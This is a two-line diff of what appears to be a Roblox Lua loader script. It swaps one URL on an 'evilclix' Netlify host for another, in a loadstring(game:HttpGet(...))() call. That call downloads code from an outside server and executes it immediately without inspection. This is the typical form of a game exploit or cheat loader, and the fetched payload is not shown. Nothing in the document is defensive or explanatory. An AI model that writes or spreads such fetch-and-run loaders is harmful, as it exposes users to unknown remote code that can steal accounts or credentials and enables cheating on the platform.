@@ -1,1 +1,2 @@
-loadstring(game:HttpGet("https://evilclix.netlify.app/c/821e30778ed065f305a3e9e8eaa60c0c"))()
+
+loadstring(game:HttpGet("https://evilclix.netlify.app/"))()
